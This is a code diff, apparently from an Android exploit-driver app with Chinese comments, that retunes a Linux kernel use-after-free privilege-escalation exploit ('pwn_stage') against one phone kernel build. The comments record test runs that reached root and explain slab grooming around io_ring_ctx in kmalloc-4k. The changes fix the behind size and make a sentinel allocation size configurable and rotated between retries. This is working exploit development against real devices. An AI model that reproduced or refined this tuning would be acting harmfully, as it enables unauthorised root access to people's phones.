@@ -1962,19 +1962,23 @@ done
             return "env REBIRTH_SCAN=1 REBIRTH_TIMING=1 " +
                 "KP_BEHIND_SIZE=$bsz REBIRTH_PREFILL_PLAIN=$p REBIRTH_GROOM_WAIT_MS=$g "
         }
-        // X60 GT 10.0.0.175 (gfb0096ef85d2)：12-30 16:26 实测沿用 g240cf 首轮
-        // behind=512 (skb data ~1216) 23s 内 ooo1=91、1 次 rmem=0 root=1，UAF 已打穿，
-        // 但 Stage A 二次采样读回全 0x4242...（'B' 哨兵抢占 UAF 槽，slide_ok=0），
-        // 说明该 5.10.236 构建的 io_ring_ctx 与 'B' 哨兵同落在 kmalloc-4k。
-        // 首轮换 behind=2048 (skb data ~2752, kmalloc-4k) 与 ring 对齐，并保留
-        // 高门限相位的 prefill=2560/groom=40；后续重试仍覆盖 1024/512 等 kmalloc-2k 档。
+        // X60 GT 10.0.0.175 (gfb0096ef85d2)：12-30 三轮实测结论：
+        // 1) behind=512/2560/40（23s 内 ooo1=91、1 次 rmem=0 root=1）唯一打穿 UAF，
+        //    但二次采样读回 2047B 全 0x42，即 'B' 哨兵(FULL_LEAK_AUX_B_SIZE=2048,
+        //    skb data ~2752, kmalloc-4k) 抢占了 io_ring_ctx 的槽；
+        // 2) behind=1024 门限命中率跌至 3%，behind=2048 更跌至 2%，均 0 次真命中，
+        //    说明 behind 必须固定 512，不能靠放大 behind 对齐 slab。
+        // 因此 pwn_stage_240cf_agi175 将 'B' 哨兵尺寸做成运行时 KP_AUX_B_SIZE，
+        // 首轮缩到 1024 (skb data ~1728) 让哨兵离开 ring 所在 slab，重试轮换多档。
         val agi175Kernel = deviceInfo().kernel.contains("gfb0096ef85d2")
         fun agi175ScanEnv(phase: Int): String {
-            val bsz = intArrayOf(2048, 1536, 2560, 1024, 512, 3072)[phase % 6]
+            val bsz = 512
+            val auxB = intArrayOf(1024, 512, 1536, 256, 768, 2048)[phase % 6]
             val p = intArrayOf(2560, 2560, 2304, 2816, 2560, 2176)[phase % 6]
             val g = intArrayOf(40, 40, 25, 60, 45, 30)[phase % 6]
             return "env REBIRTH_SCAN=1 REBIRTH_TIMING=1 " +
-                "KP_BEHIND_SIZE=$bsz REBIRTH_PREFILL_PLAIN=$p REBIRTH_GROOM_WAIT_MS=$g "
+                "KP_BEHIND_SIZE=$bsz KP_AUX_B_SIZE=$auxB " +
+                "REBIRTH_PREFILL_PLAIN=$p REBIRTH_GROOM_WAIT_MS=$g "
         }
         fun startStage(env: String) {
             // 【坑】环境变量必须经 env 传给 setsid 启动的程序。直接写 `setsid REBIRTH_SCAN=1 ./pwn_stage`
@@ -2252,7 +2256,7 @@ done
             )
             agi175Kernel -> runStage(
                 agi175ScanEnv(0),
-                "启动 pwn_stage（X60 GT 10.0.0.175 全量扫描 + behind=2048 相位）…",
+                "启动 pwn_stage（X60 GT 10.0.0.175 全量扫描 + behind=512 / KP_AUX_B_SIZE=1024）…",
                 exploitTimeoutMs, 25_000L, fatalOnMiss = true, stageBBudgetMs = 240_000L
             )
             agi240Kernel -> runStage(
